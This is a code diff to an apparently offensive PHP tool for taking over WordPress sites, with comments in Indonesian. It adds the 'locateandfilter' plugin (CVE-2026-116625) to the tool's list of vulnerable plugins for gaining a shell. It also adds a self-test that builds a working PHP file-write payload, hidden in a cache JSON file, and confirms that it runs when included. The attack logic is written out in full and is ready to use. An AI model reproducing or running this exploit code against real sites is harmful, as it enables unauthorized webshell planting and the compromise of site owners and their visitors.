@@ -182,7 +182,7 @@ function cmd_shell(Http $h, array $opts) {
     $shell = acquire_shell($h, $opts, $recon);
     if (!$shell) {
         bad('shell belum dapat');
-        dim('butuh: plugin vulnerable (wp-file-manager / simple-file-list / revslider / wp-symposium / pro-elements / elementor-pro / forminator / ninja-forms-uploads / activitypub / gravityforms / wp-rocket / acf-extended / the-events-calendar) ATAU kredensial (-U/-P)');
+        dim('butuh: plugin vulnerable (wp-file-manager / simple-file-list / revslider / wp-symposium / pro-elements / elementor-pro / forminator / ninja-forms-uploads / activitypub / gravityforms / wp-rocket / locateandfilter / acf-extended / the-events-calendar) ATAU kredensial (-U/-P)');
         record('shell', null);
         exit(1);
     }
@@ -1049,6 +1049,37 @@ function cmd_selftest() {
         : bad('shell v4 wpconfig runtime: ' . json_encode([$jw0, $jw1, $jw2, $jw3, $jw4, $jw5, $cfgAfter2]));
     foreach (['wp-config.php', 'wp-config.php.bbhx-bak', 'payload_wp.php', 'run.php'] as $fx) @unlink($wd . DIRECTORY_SEPARATOR . $fx);
     @rmdir($wd);
+    // 6d) locateandfilter (CVE-2026-116625): payload bebas kutip/backslash, lint, simulasi include cache JSON
+    $lafP = laf_payload();
+    $lafClean = !has($lafP, "'") && !has($lafP, '"') && !has($lafP, '\\')
+        && has($lafP, '<?php while(ob_get_level())ob_end_clean();')
+        && has($lafP, 'file_put_contents(ABSPATH.base64_decode($_POST[0]),base64_decode($_POST[1]))')
+        && has($lafP, 'exit;?>');
+    $lafDir = sys_get_temp_dir() . DIRECTORY_SEPARATOR . 'bbhx_selftest_laf';
+    @mkdir($lafDir, 0777, true);
+    $lafCache = $lafDir . DIRECTORY_SEPARATOR . 'cache-preview.json';
+    file_put_contents($lafCache, '{"data":[],"index":{"markers":{"' . $lafP . '-red-white":{"symbol":' . json_encode($lafP) . '}}}}');
+    $lafRun = $lafDir . DIRECTORY_SEPARATOR . 'run.php';
+    file_put_contents($lafRun, '<?php define("ABSPATH", ' . var_export($lafDir . DIRECTORY_SEPARATOR, true) . ');'
+        . '$_POST = [0 => base64_encode("laf_out.txt"), 1 => base64_encode("LAF-WRITE-OK")];'
+        . 'include ' . var_export($lafCache, true) . ';');
+    $oLaf = []; $rcLaf = 1;
+    exec(escapeshellarg(PHP_BINARY) . ' ' . escapeshellarg($lafRun) . ' 2>&1', $oLaf, $rcLaf);
+    $lafOut = implode("\n", $oLaf);
+    $lafWritten = (string) @file_get_contents($lafDir . DIRECTORY_SEPARATOR . 'laf_out.txt');
+    $lafLint = $lafDir . DIRECTORY_SEPARATOR . 'payload.php';
+    file_put_contents($lafLint, $lafP);
+    $oLaf2 = []; $rcLaf2 = 1;
+    exec(escapeshellarg(PHP_BINARY) . ' -l ' . escapeshellarg($lafLint) . ' 2>&1', $oLaf2, $rcLaf2);
+    $okLaf = $lafClean && $rcLaf === 0 && has($lafOut, laf_ok_marker()) && $lafWritten === 'LAF-WRITE-OK' && $rcLaf2 === 0;
+    $okLaf ? ok('locateandfilter payload OK (tanpa kutip/backslash, lint bersih, include cache JSON -> tulis file + penanda LA:OK)')
+        : bad('locateandfilter payload: ' . json_encode(['clean' => $lafClean, 'out' => $lafOut, 'written' => $lafWritten, 'lint' => implode(' | ', $oLaf2)]));
+    $okLafRel = laf_uploads_rel(new Http('http://x.test'), 'http://x.test/wp-content/uploads/') === 'wp-content/uploads/'
+        && laf_uploads_rel(new Http('http://x.test/blog'), 'http://x.test/blog/wp-content/uploads/') === 'wp-content/uploads/'
+        && laf_uploads_rel(new Http('http://x.test'), '') === 'wp-content/uploads/';
+    $okLafRel ? ok('laf_uploads_rel OK (root, subdir /blog, fallback)') : bad('laf_uploads_rel salah');
+    foreach (['cache-preview.json', 'run.php', 'payload.php', 'laf_out.txt'] as $fx) @unlink($lafDir . DIRECTORY_SEPARATOR . $fx);
+    @rmdir($lafDir);
     // 7) revslider zip: cuma 1 entry revslider/<shell>
     $rz = revslider_zip_file('bbhx.php');
     $okRz = $rz && is_file($rz);
@@ -1078,6 +1109,7 @@ function cmd_selftest() {
         'activitypub'      => ['version' => '9.4.3'],
         'gravityforms'     => ['version' => '3.2.1'],
         'wp-rocket'        => ['version' => '3.24.1'],
+        'locateandfilter'  => ['version' => '1.7'],
     ], null);
     $notHit = array_diff($dbSlugs, array_column($hits, 'slug'));
     ($missing || $notHit) ? bad('vuln_db/probe: missing=' . implode(',', $missing) . ' nothit=' . implode(',', $notHit))
